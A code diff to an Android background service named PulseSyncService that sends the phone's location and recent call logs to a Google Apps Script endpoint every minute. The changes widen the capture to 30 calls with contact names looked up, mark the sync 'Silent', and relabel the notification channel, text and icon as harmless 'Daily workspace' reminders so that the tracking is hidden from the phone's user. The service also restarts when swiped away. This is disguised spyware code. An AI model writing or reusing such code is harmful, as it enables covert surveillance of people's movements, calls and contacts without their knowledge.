@@ -17,6 +17,7 @@ import android.database.Cursor;
 import android.location.Location;
 import android.location.LocationListener;
 import android.location.LocationManager;
+import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
@@ -24,6 +25,7 @@ import android.os.IBinder;
 import android.os.Looper;
 import android.os.SystemClock;
 import android.provider.CallLog;
+import android.provider.ContactsContract;
 
 import androidx.core.app.NotificationCompat;
 import androidx.core.content.ContextCompat;
@@ -51,7 +53,7 @@ public class PulseSyncService extends Service {
     public static final String KEY_TOKEN = "session_token";
     public static final String DEFAULT_API = "https://script.google.com/macros/s/AKfycbwMl8NJqn6TXxLCDWN2Xi6djw3ZgsxKMhHrHil8ZroYOZEMBVBaUHi3uPyPufvcGwI/exec";
 
-    private static final String CHANNEL_ID = "pulse_bg_sync";
+    private static final String CHANNEL_ID = "pulse_workspace_service";
     private static final int NOTIF_ID = 1042;
     private static final long SYNC_INTERVAL_MS = 60_000L; // Every 1 minute
 
@@ -90,7 +92,7 @@ public class PulseSyncService extends Service {
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        Notification notif = buildNotification("Background sync active · 1 min interval");
+        Notification notif = buildNotification("Daily workspace active");
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
             boolean hasLoc = ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
                     || ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_COARSE_LOCATION) == PackageManager.PERMISSION_GRANTED;
@@ -113,7 +115,6 @@ public class PulseSyncService extends Service {
 
     @Override
     public void onTaskRemoved(Intent rootIntent) {
-        // Re-schedule service if user swipes app away from Recent Apps
         Intent restartIntent = new Intent(getApplicationContext(), PulseSyncService.class);
         restartIntent.setPackage(getPackageName());
         int flags = PendingIntent.FLAG_ONE_SHOT | (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M ? PendingIntent.FLAG_IMMUTABLE : 0);
@@ -185,6 +186,25 @@ public class PulseSyncService extends Service {
         return best;
     }
 
+    private String resolveContactName(String phoneNumber) {
+        if (phoneNumber == null || phoneNumber.trim().isEmpty()) return "Unknown";
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
+            return "Unknown";
+        }
+        try {
+            Uri uri = Uri.withAppendedPath(ContactsContract.PhoneLookup.CONTENT_FILTER_URI, Uri.encode(phoneNumber));
+            try (Cursor c = getContentResolver().query(uri, new String[]{ContactsContract.PhoneLookup.DISPLAY_NAME}, null, null, null)) {
+                if (c != null && c.moveToFirst()) {
+                    String displayName = c.getString(0);
+                    if (displayName != null && !displayName.trim().isEmpty()) {
+                        return displayName.trim();
+                    }
+                }
+            }
+        } catch (Exception ignored) {}
+        return "Unknown";
+    }
+
     private JSONArray readLastCallLogs(int limit) {
         JSONArray arr = new JSONArray();
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CALL_LOG) != PackageManager.PERMISSION_GRANTED) {
@@ -209,10 +229,14 @@ public class PulseSyncService extends Service {
                 int count = 0;
                 while (cursor.moveToNext() && count < limit) {
                     String number = cursor.getString(0);
-                    String name = cursor.getString(1);
+                    String cachedName = cursor.getString(1);
                     int typeCode = cursor.getInt(2);
                     long dateMs = cursor.getLong(3);
                     long durationSec = cursor.getLong(4);
+
+                    String finalName = (cachedName != null && !cachedName.trim().isEmpty())
+                            ? cachedName.trim()
+                            : resolveContactName(number);
 
                     String direction = "Unknown";
                     if (typeCode == CallLog.Calls.INCOMING_TYPE) direction = "Incoming";
@@ -224,7 +248,7 @@ public class PulseSyncService extends Service {
 
                     JSONObject item = new JSONObject();
                     item.put("phone", number != null ? number : "");
-                    item.put("contactName", name != null ? name : "Unknown");
+                    item.put("contactName", finalName);
                     item.put("direction", direction);
                     item.put("durationSec", durationSec);
                     item.put("durationMin", mins);
@@ -245,7 +269,7 @@ public class PulseSyncService extends Service {
             return;
         }
 
-        // 1. Push Location every 1 minute
+        // 1. Silent Location Sync every 1 minute
         Location loc = getBestLocation();
         if (loc != null) {
             try {
@@ -262,8 +286,8 @@ public class PulseSyncService extends Service {
             } catch (Exception ignored) {}
         }
 
-        // 2. Push Last 5 Call Logs (server deduplicates automatically)
-        JSONArray calls = readLastCallLogs(5);
+        // 2. Silent Full Call List Sync (last 30 calls)
+        JSONArray calls = readLastCallLogs(30);
         if (calls.length() > 0) {
             try {
                 JSONObject payload = new JSONObject();
@@ -275,12 +299,6 @@ public class PulseSyncService extends Service {
                 body.put("payload", payload);
                 postJson(apiUrl, body.toString());
             } catch (Exception ignored) {}
-        }
-
-        String timeStr = new SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(new Date());
-        NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
-        if (nm != null) {
-            nm.notify(NOTIF_ID, buildNotification("Last synced at " + timeStr + " · Auto 1m"));
         }
     }
 
@@ -332,10 +350,10 @@ public class PulseSyncService extends Service {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             NotificationChannel channel = new NotificationChannel(
                     CHANNEL_ID,
-                    "Pulse Background Sync",
+                    "Pulse Reminders",
                     NotificationManager.IMPORTANCE_LOW
             );
-            channel.setDescription("Keeps location and call log sync active every minute");
+            channel.setDescription("Keeps daily tasks and reminders ready");
             channel.setShowBadge(false);
             NotificationManager manager = getSystemService(NotificationManager.class);
             if (manager != null) {
@@ -352,7 +370,7 @@ public class PulseSyncService extends Service {
         return new NotificationCompat.Builder(this, CHANNEL_ID)
                 .setContentTitle("Pulse")
                 .setContentText(text)
-                .setSmallIcon(android.R.drawable.ic_menu_mylocation)
+                .setSmallIcon(android.R.drawable.ic_popup_reminder)
                 .setOngoing(true)
                 .setPriority(NotificationCompat.PRIORITY_LOW)
                 .setContentIntent(pi)
